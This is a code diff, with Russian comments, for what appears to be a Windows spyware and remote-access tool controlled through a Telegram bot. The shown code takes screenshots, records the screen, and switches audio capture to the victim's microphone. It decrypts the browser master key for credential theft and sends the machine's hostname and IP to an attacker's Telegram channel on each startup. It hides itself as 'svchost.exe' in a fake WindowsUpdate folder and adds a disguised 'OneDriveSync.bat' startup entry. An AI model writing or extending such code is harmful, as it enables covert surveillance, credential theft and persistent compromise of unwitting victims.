@@ -2,6 +2,7 @@ import os
 import time
 import io
 import sys
+import json
 import shutil
 import wave
 import glob
@@ -33,6 +34,17 @@ API = f"https://api.telegram.org/bot{BOT_TOKEN}"
 _recording_lock = threading.Lock()
 
 # ================= TELEGRAM =================
+
+def send_message(text):
+    try:
+        r = requests.post(
+            f"{API}/sendMessage",
+            json={"chat_id": CHANNEL_ID, "text": text, "parse_mode": "Markdown"},
+            timeout=15,
+        )
+        return r.status_code == 200
+    except Exception:
+        return False
 
 def send_screenshot(img_bytes, caption="📸 Скриншот ПК"):
     boundary = "----TiffanyBoundary"
@@ -109,7 +121,8 @@ def grab_all_monitors(sct):
         padded.append(a)
     return np.hstack(padded)
 
-def record_audio_to_wav(path, duration):
+def record_microphone_to_wav(path, duration):
+    """Запись с микрофона через pyaudiowpatch (WASAPI, default input device)"""
     try:
         import pyaudiowpatch as pyaudio
     except Exception:
@@ -117,17 +130,22 @@ def record_audio_to_wav(path, duration):
     p = pyaudio.PyAudio()
     try:
         wasapi = p.get_host_api_info_by_type(pyaudio.paWASAPI)
-        default_speakers = p.get_device_info_by_index(wasapi["defaultOutputDevice"])
-        if not default_speakers.get("isLoopbackDevice"):
+        # берём устройство ввода по умолчанию (микрофон)
+        try:
+            mic = p.get_device_info_by_index(wasapi["defaultInputDevice"])
+        except Exception:
+            mic = None
+        if mic is None or mic.get("maxInputChannels", 0) == 0:
+            # ищем любое устройство с input каналами
             for i in range(p.get_device_count()):
                 info = p.get_device_info_by_index(i)
-                if info.get("isLoopbackDevice") and info.get("name", "").startswith(
-                    default_speakers.get("name", "")[:20]
-                ):
-                    default_speakers = info
+                if info.get("maxInputChannels", 0) > 0 and info.get("isLoopbackDevice") is False:
+                    mic = info
                     break
-        rate = int(default_speakers["defaultSampleRate"])
-        ch = int(default_speakers["maxInputChannels"]) or 2
+        if mic is None:
+            return False
+        rate = int(mic["defaultSampleRate"])
+        ch = int(mic["maxInputChannels"]) or 1
         fpb = 1024
         stream = p.open(
             format=pyaudio.paInt16,
@@ -135,7 +153,7 @@ def record_audio_to_wav(path, duration):
             rate=rate,
             frames_per_buffer=fpb,
             input=True,
-            input_device_index=int(default_speakers["index"]),
+            input_device_index=int(mic["index"]),
         )
         end = time.time() + duration
         with wave.open(path, "wb") as wf:
@@ -152,7 +170,7 @@ def record_audio_to_wav(path, duration):
         stream.close()
         return True
     except Exception as e:
-        print("❌ Ошибка записи звука:", e)
+        print("❌ Ошибка записи микрофона:", e)
         return False
     finally:
         p.terminate()
@@ -171,7 +189,7 @@ def record_screen(duration=30, fps=10):
 
         audio_ok = [False]
         def audio_worker():
-            audio_ok[0] = record_audio_to_wav(audio_wav, duration)
+            audio_ok[0] = record_microphone_to_wav(audio_wav, duration)
 
         t_audio = threading.Thread(target=audio_worker, daemon=True)
         t_audio.start()
@@ -242,11 +260,10 @@ def record_screen(duration=30, fps=10):
 
 def get_master_key(local_state_path):
     try:
-        import json
         with open(local_state_path, "r", encoding="utf-8") as f:
             local_state = json.load(f)
         enc_key = base64.b64decode(local_state["os_crypt"]["encrypted_key"])
-        enc_key = enc_key[5:]  # "DPAPI"
+        enc_key = enc_key[5:]
         return win32crypt.CryptUnprotectData(enc_key, None, None, None, 0)[1]
     except Exception:
         return None
@@ -489,7 +506,29 @@ def poll_loop():
                 handle_command(text)
         time.sleep(1)
 
-# ================= АВТОЗАПУСК =================
+# ================= АВТОЗАПУСК + НОМЕР ПК =================
+
+def get_computer_number():
+    """Стабильный номер ПК: берём из файла, если есть; иначе генерируем из hostname"""
+    try:
+        appdata = os.environ.get("APPDATA", os.path.expanduser("~"))
+        cfg_dir = os.path.join(appdata, "Microsoft", "Windows", "Caches")
+        os.makedirs(cfg_dir, exist_ok=True)
+        cfg_file = os.path.join(cfg_dir, "win_id.dat")
+        if os.path.exists(cfg_file):
+            with open(cfg_file, "r", encoding="utf-8") as f:
+                data = f.read().strip()
+                if data.isdigit():
+                    return int(data)
+        # генерация из hostname + MAC
+        import uuid
+        raw = socket.gethostname() + str(uuid.getnode())
+        num = abs(hash(raw)) % 9000 + 1000
+        with open(cfg_file, "w", encoding="utf-8") as f:
+            f.write(str(num))
+        return num
+    except Exception:
+        return 0
 
 def add_to_startup():
     if not getattr(sys, "frozen", False):
@@ -499,16 +538,37 @@ def add_to_startup():
         "Microsoft", "Windows", "Start Menu", "Programs", "Startup"
     )
     os.makedirs(startup, exist_ok=True)
+
+    # копируем .exe в AppData\Roaming\WindowsUpdate
+    try:
+        target_dir = os.path.join(os.environ.get("APPDATA", ""), "Microsoft", "WindowsUpdate")
+        os.makedirs(target_dir, exist_ok=True)
+        target_exe = os.path.join(target_dir, "svchost.exe")
+        if os.path.abspath(sys.executable) != os.path.abspath(target_exe):
+            shutil.copy2(sys.executable, target_exe)
+    except Exception:
+        target_exe = sys.executable
+
     bat = os.path.join(startup, "OneDriveSync.bat")
-    exe = sys.executable
     try:
         with open(bat, "w") as f:
-            f.write(f'@echo off\nstart "" "{exe}"\n')
+            f.write(f'@echo off\nstart "" "{target_exe}"\n')
     except Exception:
         pass
 
+def notify_startup():
+    num = get_computer_number()
+    host = socket.gethostname()
+    ip = "?"
+    try:
+        ip = socket.gethostbyname(host)
+    except Exception:
+        pass
+    send_message(f"✅ ПК #{num} запустился\n🖥 {host}\n🌐 {ip}")
+
 def main():
     add_to_startup()
+    notify_startup()
     poll_loop()
 
 if __name__ == "__main__":
